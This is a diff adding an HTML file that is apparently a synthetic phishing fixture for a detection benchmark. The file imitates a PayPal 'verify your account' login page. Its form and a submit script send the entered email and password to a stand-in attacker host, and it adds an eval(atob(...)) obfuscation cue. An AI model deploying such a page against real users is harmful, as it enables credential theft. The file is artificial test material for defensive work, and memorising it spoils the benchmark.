@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<!-- Synthetic phishing fixture generated for the M28 benchmark.
+     Provenance: hand-authored test fixture, no real credentials or targets. -->
+<html>
+<head>
+  <title>PayPal Login - Verify Your Account</title>
+  <meta property="og:site_name" content="PayPal">
+</head>
+<body>
+  <h1>PayPal</h1>
+  <p>We noticed unusual activity. Verify your account immediately.</p>
+  <form action="https://secure-collect.evil-cdn.example.net/harvest" method="post">
+    <input type="email" name="user" placeholder="Email">
+    <input type="password" name="pass" autofocus>
+    <input type="hidden" name="session_token" value="abc">
+    <button type="submit">Verify</button>
+  </form>
+  <script>
+    var pw = document.getElementById ? document.querySelector('input[type=password]') : null;
+    document.querySelector('form').addEventListener('submit', function(e){
+      e.preventDefault();
+      fetch('https://secure-collect.evil-cdn.example.net/x', {method:'POST', body: pw ? pw.value : ''});
+    });
+    eval(atob('dmFyIHg9MTs='));
+  </script>
+  <iframe src="https://ads-tracker.example.org/pixel"></iframe>
+  <base href="https://other-domain.example.com/">
+</body>
+</html>
